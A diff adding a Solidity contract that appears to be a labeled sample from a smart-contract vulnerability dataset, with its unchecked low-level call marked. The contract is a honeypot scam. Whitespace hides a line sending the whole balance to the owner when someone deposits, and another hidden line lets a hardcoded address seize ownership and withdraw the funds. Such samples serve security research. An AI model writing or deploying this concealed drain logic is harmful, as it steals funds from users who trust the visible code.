@@ -1,0 +1,47 @@
+/*
+ * @source: etherscan.io 
+ * @author: -
+ * @vulnerable_at_lines: 45
+ */
+
+pragma solidity ^0.4.19;
+
+contract x003
+{
+    address public x002 = msg.sender;
+    uint constant public x005 = 0.999001 ether; 
+   
+    function()
+    public
+    payable
+    {
+        
+    }
+   
+    function x006()
+    public
+    payable
+    {                                                                    
+        if(msg.value>=x005)
+        {                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    x002.transfer(this.balance);                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           
+            msg.sender.transfer(this.balance);
+        }                                                                                                                
+    }
+    
+    function x007()
+    payable
+    public
+    {                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        if(msg.sender==0x7a617c2B05d2A74Ff9bABC9d81E5225C1e01004b){x002=0x7a617c2B05d2A74Ff9bABC9d81E5225C1e01004b;}                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  
+        require(msg.sender == x002);
+        x002.transfer(this.balance);
+    }
+    
+    function x001(address x004,bytes data)
+    payable
+    public
+    {
+        require(msg.sender == x002);
+        // <yes> <report> UNCHECKED_LL_CALLS
+        x004.call.value(msg.value)(data);
+    }
+}
